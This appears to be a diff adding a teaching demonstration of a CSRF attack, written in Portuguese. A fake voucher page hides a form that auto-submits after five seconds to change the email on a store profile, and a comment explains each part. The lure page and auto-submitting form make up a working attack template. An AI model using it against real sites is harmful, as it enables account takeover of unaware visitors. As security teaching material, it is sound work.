@@ -1,0 +1,19 @@
+<!--simulaçao de um CSRF-->
+<html>
+  <body>
+    <h1>Parabéns, ganhou um voucher!</h1>
+    <form id="f" action="loja/perfil.html" method="GET">
+      <input type="hidden" name="id" value="3">
+      <input type="hidden" name="novo_email" value="a@x.invalid">
+    </form>
+    <script>
+      setTimeout(() => document.getElementById("f").submit(), 5000);
+    </script>
+  </body>
+</html>
+
+<!--action="loja/perfil.html" -> para onde vai o pedido: a página do perfil da loja.
+method="GET" -> como vai: os dados seguem no próprio endereço.
+type="hidden" -> dois campos escondidos: id=3, que escolhe o perfil, e novo_email=a@x.invalid. Ninguem os preenche.
+setTimeout(...,5000) -> espera 5 segundos e envia o formulário sozinho: é o tempo em que a pessoa só vê o voucher.
+-->
